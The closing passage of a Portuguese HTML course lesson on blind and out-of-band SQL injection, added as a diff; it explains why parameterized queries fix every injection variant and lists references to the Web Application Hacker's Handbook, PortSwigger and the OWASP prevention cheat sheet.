+<p>Essa é a razão pela qual as recomendações de correção nos dois relatórios ("substituir consultas dinâmicas por queries parametrizadas em todos os fluxos", "parametrizar consulta com bind variables") miram a causa estrutural — a mesma explicada na Parte 1 desta série — em vez de qualquer sintoma específico (erro visível, UNION funcional). Prepared statements fecham simultaneamente classic, error-based, boolean-based, time-based <em>e</em> OAST, porque todos exploram o mesmo ponto: dado do usuário sendo re-parseado como sintaxe SQL.</p>
+
+<p class="source">Leitura oficial indicada pelo professor (slide 29 do 0x07-sqli.pdf, "Referências"): <em>The Web Application Hacker's Handbook</em>, 2ª edição, Stuttard &amp; Pinto — Capítulo 9, até a página 338 (mesma leitura da Parte 1; o slide não separa referências por subtópico). Nota de escopo: o slide oficial cobre explicitamente Blind SQL Injection e Blind Time-Based SQL Injection como seções próprias — mas não usa o termo OAST/out-of-band em nenhum momento; a seção OAST desta lição é conhecimento adicional (PortSwigger), não conteúdo do slide. Fonte primária recomendada: PortSwigger Web Security Academy — <a href="https://portswigger.net/web-security/sql-injection/blind" target="_blank" rel="noopener">"What is Blind SQL Injection? Tutorial &amp; Examples"</a> (cobre conditional responses, conditional errors, time delays e OAST na mesma página). Sobre OAST especificamente: PortSwigger, <a href="https://portswigger.net/blog/oast-out-of-band-application-security-testing" target="_blank" rel="noopener">"OAST (Out-of-band Application Security Testing)"</a> (Dafydd Stuttard, 2017). Mitigação: OWASP <a href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">SQL Injection Prevention Cheat Sheet</a>.</p>
+
+<div class="nav">
+<a href="0014-sql-injection-parte-1-union-error.html">&larr; 0012 · SQL Injection Parte 1: UNION e Error-Based</a>
+<a href="0016-injecao-xml-xxe.html">0014 · Injeção de XML / XXE &rarr;</a>
+</div>
+
+</div>
+</div>
+</body>
+</html>
